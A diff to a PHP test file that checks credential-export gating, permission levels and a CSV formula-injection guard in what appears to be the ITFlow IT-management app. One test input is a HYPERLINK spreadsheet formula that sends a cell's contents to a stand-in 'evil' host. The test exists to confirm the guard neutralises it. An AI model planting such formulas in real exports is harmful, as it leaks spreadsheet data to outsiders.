@@ -59,13 +59,13 @@ $sso = ['id' => 8, 'name' => 'Sam', 'is_admin' => false, 'has_password' => false
 $r = vaultBulkExportGateCore($db, $stale, $sso, [['id' => 1, 'client_id' => 0]], 'credential_csv_export', 15, 30, $now, $rec, fn (int $c): bool => true, $notify);
 dsF_ok($r['allowed'] === true, 'SSO user (no local password) has no step-up to satisfy, same as the per-row guard');
 
-// IR29: formula guard on Name / Description / URI; secrets raw
+// IR29: formula guard on Name / Description / URI; secrets reversibly guarded
 use ITFlow\Reports\ReportExport as RE;
 dsF_ok(RE::cell('=HYPERLINK("https://evil/?"&D2,"x")') === "'=HYPERLINK(\"https://evil/?\"&D2,\"x\")", 'a formula name is neutralised');
 $src = (string) file_get_contents($root . '/agent/post/credential.php');
 $block = substr($src, (int) strpos($src, "export_credentials_csv"), 4000);
 dsF_ok(!str_contains($block, "'[withheld]'") && str_contains($block, 'vaultBulkExportGate('), 'handler: gate called, no placeholder rows written');
-dsF_ok(str_contains($block, 'ReportExport::cell($row[\'credential_name\'])') && !str_contains($block, 'ReportExport::cell($credential_password)'), 'handler: name guarded, password raw');
+dsF_ok(str_contains($block, 'ReportExport::cell($row[\'credential_name\'])') && !str_contains($block, 'ReportExport::cell($credential_password)'), 'handler: name guarded, password not through the one-way guard');
 $cl = (string) file_get_contents($root . '/agent/post/client.php');
 dsF_ok(str_contains($cl, "vaultBulkExportGate(\$mysqli, \$pdf_cred_rows, 'client_pdf_export')") && !str_contains($cl, "= '[withheld]'"), 'department PDF: gate called once, no placeholder');
 dsF_ok(str_contains($cl, 'lookupUserPermission("module_credential") >= 3') && !str_contains($cl, 'lookupUserPermission("module_credential") >= 1) {\n        $export_credentials'), 'department PDF: credentials section needs module_credential level 3 (same as the CSV)');
